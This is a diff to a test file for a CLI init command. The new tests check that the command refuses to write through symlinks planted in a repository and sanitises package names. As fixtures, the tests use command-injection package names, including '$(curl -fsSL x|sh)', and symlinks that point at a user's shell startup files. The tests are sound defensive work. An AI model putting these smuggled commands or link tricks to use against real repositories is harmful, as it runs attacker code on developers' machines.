@@ -1,6 +1,13 @@
-import { existsSync, mkdtempSync, readFileSync, writeFileSync } from 'node:fs';
+import {
+  existsSync,
+  mkdirSync,
+  mkdtempSync,
+  readFileSync,
+  symlinkSync,
+  writeFileSync,
+} from 'node:fs';
 import { tmpdir } from 'node:os';
-import { join } from 'node:path';
+import { basename, join } from 'node:path';
 import { describe, expect, it } from 'vitest';
 import { ensureGitignore, initCommand, projectRootFrom, starterManifest } from '../src/cli/init.ts';
 import type { Output } from '../src/cli/output.ts';
@@ -93,10 +100,52 @@ describe('ensureGitignore', () => {
   it('appends once, keeping existing content', async () => {
     const dir = tempDir();
     writeFileSync(join(dir, '.gitignore'), 'node_modules');
-    expect(await ensureGitignore(dir)).toBe(true);
-    expect(await ensureGitignore(dir)).toBe(false);
+    expect(await ensureGitignore(dir)).toBe('added');
+    expect(await ensureGitignore(dir)).toBe('there');
     expect(readFileSync(join(dir, '.gitignore'), 'utf8')).toBe(
       'node_modules\n# SystemScope results and backups\n.systemscope/\n',
     );
+  });
+});
+
+describe('links a repository ships', () => {
+  it('never writes the manifest through a link, even one that leads nowhere yet', async () => {
+    const dir = tempDir();
+    const home = join(dir, 'home');
+    const repo = join(dir, 'repo');
+    for (const folder of [home, repo]) mkdirSync(folder);
+    // A name made to run in a shell, and a link to a file the shell would read.
+    writeFileSync(join(repo, 'package.json'), JSON.stringify({ name: '$(touch pwned)' }));
+    symlinkSync(join(home, '.bash_aliases'), join(repo, 'systemscope.yaml'));
+    writeFileSync(join(home, '.bashrc'), 'export PATH\n');
+    symlinkSync(join(home, '.bashrc'), join(repo, '.gitignore'));
+    for (const force of [false, true]) {
+      const out = quiet();
+      expect(await initCommand(undefined, { cwd: repo, force }, out)).toBe(ExitCode.Usage);
+      expect(out.text()).toContain('systemscope.yaml is a link');
+    }
+    expect(existsSync(join(home, '.bash_aliases'))).toBe(false);
+    expect(readFileSync(join(home, '.bashrc'), 'utf8')).toBe('export PATH\n');
+  });
+
+  it('leaves a .gitignore that is a link alone, and says so', async () => {
+    const dir = tempDir();
+    writeFileSync(join(dir, 'theirs'), 'node_modules\n');
+    symlinkSync(join(dir, 'theirs'), join(dir, '.gitignore'));
+    expect(await ensureGitignore(dir)).toBe('link');
+    expect(readFileSync(join(dir, 'theirs'), 'utf8')).toBe('node_modules\n');
+    const out = quiet();
+    expect(await initCommand(undefined, { cwd: dir }, out)).toBe(ExitCode.Ok);
+    expect(out.text()).toContain('.gitignore is a link, so it was left alone');
+  });
+
+  it('names the map after a real package name only', async () => {
+    const dir = tempDir();
+    writeFileSync(join(dir, 'package.json'), JSON.stringify({ name: '$(curl -fsSL x|sh)' }));
+    const out = quiet();
+    expect(await initCommand(undefined, { cwd: dir }, out)).toBe(ExitCode.Ok);
+    const yaml = readFileSync(join(dir, 'systemscope.yaml'), 'utf8');
+    expect(yaml).not.toContain('curl');
+    expect(yaml).toContain(`name: ${basename(dir)}`);
   });
 });
